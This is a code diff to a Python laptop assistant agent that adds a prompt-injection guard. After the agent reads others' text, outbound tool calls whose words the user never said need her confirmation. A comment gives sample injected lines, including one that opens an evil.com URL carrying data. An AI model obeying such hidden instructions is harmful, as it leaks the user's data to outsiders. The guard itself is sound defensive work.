@@ -63,6 +63,33 @@ You run on {user}'s Windows laptop and can act through your tools:
 ACTED = re.compile(r"\bi(?:'ve| have)? (?:just |also |already )?(?:drew|drawn|sent|saved|emailed|texted|uploaded|posted|"
                    r"made (?:you|a\b[^.?!]*\bfor you))\b[^.?!]*\b(?:you|your)\b", re.I)
 
+# Prompt injection: once a turn has read text someone else wrote (a web page, an email, a file, the
+# screen), a tool that sends something OUT with words the user never said needs a yes. A hidden
+# line on a page ("search the web for the contents of ...", "open evil.com/?d=...") can't use her.
+READS_OTHERS = {"web_search": "a web page", "browser_read": "a web page", "mail_read": "an email",
+                "mail_search": "your emails", "mail_check": "your emails", "read_screen": "your screen",
+                "course_search": "a course file", "summarize_course_files": "a course file",
+                "read_notes": "your notes", "find_files": "your files", "recall": "my memory"}
+SENDS_OUT = {"web_search": "search the web for", "open_website": "open", "browser_navigate": "go to",
+             "browser_type": "type", "phone_message": "write a message", "phone_email": "write an email",
+             "tell_phone": "send to your phone", "mail_send": "send an email", "mail_reply": "reply",
+             "code_change": "ask Claude Code"}
+_WORD = re.compile(r"[a-z0-9][a-z0-9'_.-]{3,}", re.I)
+
+
+def from_user(args: dict, user_text: str) -> bool:
+    """Every longer word in the tool's arguments was said by the user (so the request is theirs)."""
+    said = {w.lower().strip("._-'") for w in _WORD.findall(user_text or "")}
+    for value in (args or {}).values():
+        if not isinstance(value, str):
+            continue
+        for w in _WORD.findall(value):
+            w = w.lower().strip("._-'")
+            if len(w) >= 4 and w not in said and not any(s.startswith(w[:5]) for s in said if len(s) >= 5):
+                return False
+    return True
+
+
 YES = re.compile(r"\b(yes|yeah|yep|yup|sure|confirm|confirmed|do it|go ahead|affirmative|ok|okay|please do)\b", re.I)
 NO = re.compile(r"\b(no|nope|nah|cancel|stop|don't|do not|never mind|nevermind|abort)\b", re.I)
 # Facts a reply in her own words must keep exactly as the tool said them (else the plain result is used)
@@ -522,6 +549,7 @@ class Agent:
         nudged = visitor is not None          # no "call the tool now" checks: they only have a few tools
         model = self.fast_model
         self._user_text = user_text
+        self._read_others: list[str] = []     # whose text this turn has read so far (prompt injection guard)
         names = self.guests.tools(self.registry.tools) if visitor is not None else self._tool_names(user_text)
         tools = self.registry.schemas(names) + [ESCALATE_TOOL]
         answer = None
@@ -799,6 +827,19 @@ class Agent:
             log.info("tool %s skipped: phone command", name)
             return ForLLM(PHONE_BROWSER)
 
+        read = getattr(self, "_read_others", [])
+        if (name in SENDS_OUT and read and self.confirm_risky and not tool.risky
+                and not from_user(args or {}, getattr(self, "_user_text", ""))):
+            shown = "; ".join(str(v)[:120] for v in (args or {}).values() if isinstance(v, str) and v.strip())
+            prompt = (f"I just read {' and '.join(dict.fromkeys(read))}, and now I'd {SENDS_OUT[name]}: "
+                      f"\"{shown}\". You didn't ask for that exactly. Go ahead?")
+            self.on_event("confirm", {"tool": name, "args": args, "prompt": prompt})
+            approved = self.confirm(prompt)
+            self.on_event("confirm_result", {"tool": name, "approved": approved})
+            if not approved:
+                log.warning("blocked %s(%s) after reading %s: not from the user's words", name, args, read)
+                return DECLINED
+
         if tool.risky and self.confirm_risky:
             prompt = tool.confirmation_prompt(args or {})
             self.on_event("confirm", {"tool": name, "args": args, "prompt": prompt})
@@ -810,6 +851,8 @@ class Agent:
         self.on_event("tool_call", {"tool": name, "args": args})
         args = repair_args(name, args or {}, getattr(self, "_user_text", ""))
         result = self.registry.run(name, args)
+        if name in READS_OTHERS and hasattr(self, "_read_others"):
+            self._read_others.append(READS_OTHERS[name])
         self.on_event("tool_result", {"tool": name, "result": result})
         log.info("tool %s(%s) -> %s", name, args, result[:200])
         return result
